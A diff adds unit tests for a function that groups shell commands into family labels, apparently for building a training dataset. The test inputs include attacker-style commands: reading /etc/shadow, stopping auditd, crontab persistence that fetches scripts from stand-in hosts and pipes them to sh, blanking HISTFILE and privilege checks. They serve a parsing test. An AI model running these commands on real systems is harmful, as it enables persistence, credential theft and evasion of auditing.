@@ -16,6 +16,30 @@ import build_train as bt  # noqa: E402
 from insight_schema import STAGES, SYSTEM_PROMPT  # noqa: E402
 
 
+class FamilyTests(unittest.TestCase):
+    def test_family(self):
+        self.assertEqual(bt.family("cat /etc/shadow"), "cat:/etc/shadow")
+        self.assertEqual(bt.family("sudo systemctl stop auditd"), "systemctl:stop")
+        self.assertEqual(bt.family("/bin/uname -a"), "uname")
+        self.assertEqual(bt.family("cd /tmp && wget http://x.example/a.sh && chmod +x a.sh"),
+                         "cd+wget+chmod")
+        # quoted ; and | are not split; URLs, redirections and $(...) are not details (2026-11-11)
+        a = "(crontab -l 2>/dev/null; echo '*/5 * * * * curl -fsSL http://a.example/s.sh | sh') | crontab -"
+        b = '(crontab -l; echo "* * * * * wget -qO- http://198.51.100.9/x | bash") | crontab -'
+        self.assertEqual(bt.family(a), "crontab+echo")
+        self.assertEqual(bt.family(b), "crontab+echo")
+        self.assertEqual(bt.family('python3 -c "import os; os.setuid(0)"'), "python3")
+        self.assertEqual(bt.family("grep -r password /etc 2>/dev/null"), "grep:/etc")
+        self.assertEqual(bt.family("kill -9 $(pgrep xmrig)"), "kill:xmrig")
+        # 2026-11-16: segments that reduce to a flag or nothing
+        self.assertEqual(bt.family("sudo -l"), "sudo")
+        self.assertEqual(bt.family("sudo -ln"), "sudo")
+        self.assertEqual(bt.family("env --fake"), "env")
+        self.assertEqual(bt.family("env"), "env")
+        self.assertEqual(bt.family("HISTFILE=/dev/null"), "assign:HISTFILE")
+        self.assertEqual(bt.family("D=$(mktemp -d); cd $D; pwd"), "mktemp+cd+pwd")
+
+
 class ConversionTests(unittest.TestCase):
     @classmethod
     def setUpClass(cls):
